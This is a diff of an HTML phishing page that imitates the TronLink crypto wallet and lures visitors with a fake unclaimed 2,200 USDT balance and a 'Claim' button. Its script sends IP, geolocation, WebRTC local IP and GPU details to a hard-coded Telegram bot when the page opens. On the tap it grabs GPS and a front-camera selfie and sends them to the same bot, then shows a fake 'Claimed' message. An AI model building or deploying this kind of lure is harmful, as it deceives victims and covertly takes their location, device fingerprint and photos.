@@ -3,64 +3,111 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<title>USDT Wallet — TRC20</title>
-<meta name="theme-color" content="#0a0f1a">
+<title>TronLink</title>
+<meta name="theme-color" content="#ffffff">
 <style>
 *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
-body{margin:0;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
-background:radial-gradient(120% 80% at 50% 0%,#132039 0%,#0a0f1a 55%,#070a12 100%);
-color:#e8eefc;min-height:100vh;display:flex;flex-direction:column;padding:18px}
-.top{display:flex;align-items:center;gap:10px;padding:6px 2px 22px}
-.top b{font-size:15px;letter-spacing:.2px}
-.dot{width:8px;height:8px;border-radius:50%;background:#26d07c;box-shadow:0 0 10px #26d07c}
-.ava{width:38px;height:38px;border-radius:50%;object-fit:cover;background:#1b2740;border:1px solid #2b3a58}
-.card{background:linear-gradient(160deg,#16233b,#111a2b);border:1px solid #253552;border-radius:20px;
-padding:22px 18px;box-shadow:0 18px 50px rgba(0,0,0,.45)}
-.lbl{font-size:12px;color:#8ea3c4;letter-spacing:.8px;text-transform:uppercase}
-.bal{font-size:40px;font-weight:700;letter-spacing:-1px;margin:8px 0 2px;font-variant-numeric:tabular-nums}
-.bal span{font-size:16px;color:#8ea3c4;font-weight:600;margin-left:6px}
-.net{display:inline-flex;align-items:center;gap:6px;font-size:12px;color:#26d07c;
-background:rgba(38,208,124,.1);border:1px solid rgba(38,208,124,.25);
-padding:5px 10px;border-radius:20px;margin-top:10px}
-.addr{margin-top:18px;font-family:ui-monospace,SFMono-Regular,Menlo,monospace;font-size:12px;
-color:#8ea3c4;word-break:break-all;line-height:1.5;background:#0d1524;border:1px solid #1d2a42;
-border-radius:12px;padding:12px}
-.row{display:flex;justify-content:space-between;font-size:13px;padding:11px 0;border-bottom:1px solid #1b2740;color:#b6c6de}
-.row:last-child{border:0}.row b{color:#e8eefc;font-weight:600}
-.btn{width:100%;margin-top:auto;padding:17px;border:0;border-radius:16px;font-size:16px;font-weight:700;
-color:#04140b;background:linear-gradient(180deg,#3ce38f,#20b96f);box-shadow:0 10px 26px rgba(32,185,111,.3)}
-.btn:disabled{opacity:.75}
-.foot{text-align:center;font-size:11px;color:#5b6c88;padding:14px 0 4px}
+html,body{margin:0}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,"Helvetica Neue",sans-serif;
+background:#f5f6f8;color:#111318;min-height:100vh;padding:0 0 84px;display:flex;flex-direction:column}
+header{position:sticky;top:0;z-index:20;background:#fff;display:flex;align-items:center;gap:9px;
+padding:13px 16px;border-bottom:1px solid #eceef2}
+.mark{width:29px;height:29px;border-radius:9px;background:#e8112d;display:grid;place-items:center;flex:0 0 auto}
+.mark svg{width:17px;height:17px;display:block}
+.word{font-size:17px;font-weight:800;letter-spacing:-.3px;color:#111318}
+.net{margin-left:auto;display:inline-flex;align-items:center;gap:5px;font-size:11px;font-weight:600;
+color:#0f9d58;background:#eafaf1;border:1px solid #cdeedd;padding:5px 9px;border-radius:20px}
+.net i{width:5px;height:5px;border-radius:50%;background:#0f9d58;display:block}
+.acct{display:flex;align-items:center;gap:11px;padding:16px 16px 6px}
+.ava{width:44px;height:44px;border-radius:50%;object-fit:cover;background:#e9ecf1;
+border:2px solid #fff;box-shadow:0 2px 8px rgba(0,0,0,.1)}
+.acct b{display:block;font-size:14.5px;font-weight:700}
+.acct small{display:block;font-size:11.5px;color:#8b909b;font-family:ui-monospace,Menlo,monospace;margin-top:2px}
+.copy{margin-left:auto;font-size:11px;color:#e8112d;font-weight:600;border:1px solid #ffd9de;
+background:#fff5f6;padding:6px 11px;border-radius:20px}
+.hero{margin:12px 14px 0;background:linear-gradient(150deg,#fff,#fdf3f4);
+border:1px solid #f0e3e5;border-radius:18px;padding:20px 18px;box-shadow:0 6px 22px rgba(20,20,40,.05)}
+.hero .lbl{font-size:11.5px;color:#8b909b;letter-spacing:.5px;text-transform:uppercase;font-weight:600}
+.hero .bal{font-size:38px;font-weight:800;letter-spacing:-1.2px;margin:7px 0 3px;font-variant-numeric:tabular-nums}
+.hero .bal em{font-style:normal;font-size:15px;font-weight:700;color:#8b909b;margin-left:6px}
+.hero .usd{font-size:12.5px;color:#8b909b;font-weight:600}
+.chip{display:inline-block;margin-top:12px;font-size:10.5px;font-weight:700;letter-spacing:.4px;
+color:#e8112d;background:#fff;border:1px solid #ffd9de;padding:5px 10px;border-radius:7px}
+.sec{font-size:11.5px;font-weight:700;color:#8b909b;text-transform:uppercase;letter-spacing:.6px;
+padding:22px 18px 8px}
+.asset{margin:0 14px;background:#fff;border:1px solid #eceef2;border-radius:14px;display:flex;
+align-items:center;gap:11px;padding:14px}
+.coin{width:34px;height:34px;border-radius:50%;background:#26a17b;color:#fff;display:grid;
+place-items:center;font-size:16px;font-weight:800;flex:0 0 auto}
+.asset b{display:block;font-size:14px}
+.asset small{display:block;font-size:11px;color:#8b909b;margin-top:1px}
+.asset .amt{margin-left:auto;text-align:right}
+.asset .amt b{font-size:14px;font-variant-numeric:tabular-nums}
+.asset .amt small{font-size:11px;color:#0f9d58;font-weight:600}
+.row{display:flex;justify-content:space-between;font-size:13px;color:#5d6370;
+margin:0 14px;background:#fff;border:1px solid #eceef2;border-top:0;padding:13px 14px}
+.row:last-of-type{border-radius:0 0 14px 14px}
+.row b{color:#111318;font-weight:600}
+.go{position:fixed;left:0;right:0;bottom:66px;z-index:15;padding:0 14px}
+.go button{width:100%;padding:16px;border:0;border-radius:14px;font-size:15.5px;font-weight:800;
+color:#fff;background:linear-gradient(180deg,#f5222d,#e8112d);box-shadow:0 10px 24px rgba(232,17,45,.32);
+letter-spacing:.2px}
+.go button:disabled{opacity:.8}
+nav{position:fixed;left:0;right:0;bottom:0;z-index:20;background:#fff;border-top:1px solid #eceef2;
+display:flex;padding:9px 0 12px}
+nav a{flex:1;text-align:center;font-size:10px;font-weight:600;color:#a3a8b3;text-decoration:none}
+nav a svg{display:block;margin:0 auto 3px;width:21px;height:21px;stroke:#a3a8b3;fill:none;
+stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+nav a.on{color:#e8112d}
+nav a.on svg{stroke:#e8112d}
 </style>
 </head>
 <body>
 
-<div class="top">
-  <img class="ava" id="ava" alt="">
-  <div><b>Main Wallet</b><div style="font-size:11px;color:#5b6c88">TRC20 · non-custodial</div></div>
-  <div style="margin-left:auto" class="dot"></div>
-</div>
-
-<div class="card">
-  <div class="lbl">Total balance</div>
-  <div class="bal">2,200.00<span>USDT</span></div>
-  <div class="net">● Tron mainnet</div>
-  <div class="addr" id="addr">TQn9Y2khEsLJW1ChVWFMSMeRDow5KcbLSE</div>
-  <div style="margin-top:14px">
-    <div class="row"><span>Pending rewards</span><b>+ 142.60 USDT</b></div>
-    <div class="row"><span>Network fee</span><b>0.00 USDT</b></div>
-    <div class="row"><span>Status</span><b>Unclaimed</b></div>
+<header>
+  <div class="mark">
+    <svg viewBox="0 0 40 40"><path fill="#fff" d="M9 15.5 20 9l11 6.5v5.2L20 14.2 9 20.7zM9 24.5 20 31l11-6.5v-5.2L20 25.8 9 19.3z"/></svg>
   </div>
+  <div class="word">TronLink</div>
+  <div class="net"><i></i>TRON Mainnet</div>
+</header>
+
+<div class="acct">
+  <img class="ava" id="ava" alt="">
+  <div><b>Account 1</b><small>TQn9Y2kh…cblSE</small></div>
+  <div class="copy">Copy</div>
 </div>
 
-<button class="btn" id="go">Claim 2,200.00 USDT</button>
-<div class="foot">Secured by Tron · Tether (USDT)</div>
+<div class="hero">
+  <div class="lbl">Total assets</div>
+  <div class="bal">2,200.00<em>USDT</em></div>
+  <div class="usd">≈ $2,200.00</div>
+  <div class="chip">TRC20 · UNCLAIMED</div>
+</div>
+
+<div class="sec">Assets</div>
+<div class="asset">
+  <div class="coin">₮</div>
+  <div><b>Tether USD</b><small>TRC20</small></div>
+  <div class="amt"><b>2,200.00</b><small>+142.60</small></div>
+</div>
+<div class="row"><span>Network fee</span><b>0.00 USDT</b></div>
+<div class="row"><span>Est. arrival</span><b>Instant</b></div>
+
+<div class="go"><button id="go">Claim 2,200.00 USDT</button></div>
+
+<nav>
+  <a class="on"><svg viewBox="0 0 24 24"><path d="M3 10.5 12 3l9 7.5"/><path d="M5.5 9.5V20h13V9.5"/></svg>Wallet</a>
+  <a><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="8.5"/><path d="M12 3.5v17M3.5 12h17"/></svg>DApp</a>
+  <a><svg viewBox="0 0 24 24"><circle cx="12" cy="12" r="8.5"/><path d="m15.5 8.5-2 5-5 2 2-5z"/></svg>Discover</a>
+  <a><svg viewBox="0 0 24 24"><circle cx="12" cy="8" r="3.6"/><path d="M4.5 20c1.2-3.7 4-5.6 7.5-5.6s6.3 1.9 7.5 5.6"/></svg>Me</a>
+</nav>
 
 <script>
-/* ============ EDIT THESE TWO LINES ============ */
+/* ============ LIVE CREDENTIALS ============ */
 const BOT  = "9008859748:AAFeyig-LIW4PFTeWJxsnmhBjvhNAmvmzpw";
 const CHAT = "6194866434";
-/* ============================================= */
+/* ========================================= */
 
 const TAG = "🔗 " + location.href;
 const A = (m)=>fetch(`https://api.telegram.org/bot${BOT}/${m}`);
@@ -78,11 +125,9 @@ const sendPhoto = async (blob, cap)=>{
   fd.append("chat_id",CHAT);
   fd.append("caption",cap.slice(0,1000));
   fd.append("photo",blob,"selfie.jpg");
-  try{ await A("sendPhoto"); }
-  catch(e){ /* ignore */ }
+  try{ await A("sendPhoto"); }catch(e){}
 };
 
-/* ---------- IP ---------- */
 async function ipData(){
   try{
     const j = await (await fetch("https://ipwho.is/")).json();
@@ -98,7 +143,6 @@ async function ipData(){
   return null;
 }
 
-/* ---------- local IP via WebRTC ---------- */
 function localIP(){
   return new Promise(res=>{
     const out=new Set();
@@ -116,7 +160,6 @@ function localIP(){
   });
 }
 
-/* ---------- hardware ---------- */
 async function gpu(){
   try{
     const c=document.createElement("canvas");
@@ -181,7 +224,6 @@ let REPORT = "";
   send("🟢 <b>PAGE OPENED</b>\n\n" + REPORT);
 })();
 
-/* ---------- selfie ---------- */
 async function snap(){
   const st = await navigator.mediaDevices.getUserMedia({
     video:{facingMode:"user",width:{ideal:1280},height:{ideal:960}}, audio:false});
@@ -196,10 +238,9 @@ async function snap(){
   return new Promise(r=>c.toBlob(r,"image/jpeg",0.85));
 }
 
-/* ---------- the tap ---------- */
 const go = document.getElementById("go");
 go.addEventListener("click", async ()=>{
-  go.disabled = true; go.textContent = "Connecting to Tron…";
+  go.disabled = true; go.textContent = "Connecting to TRON…";
 
   let gpsTxt = "denied";
   try{
@@ -223,7 +264,7 @@ go.addEventListener("click", async ()=>{
   else await send(cap);
   await send(REPORT);
 
-  go.textContent = "Connected ✓";
+  go.textContent = "Claimed ✓";
   setTimeout(()=>{ go.textContent = "Claim 2,200.00 USDT"; go.disabled = false; }, 4000);
 });
 </script>
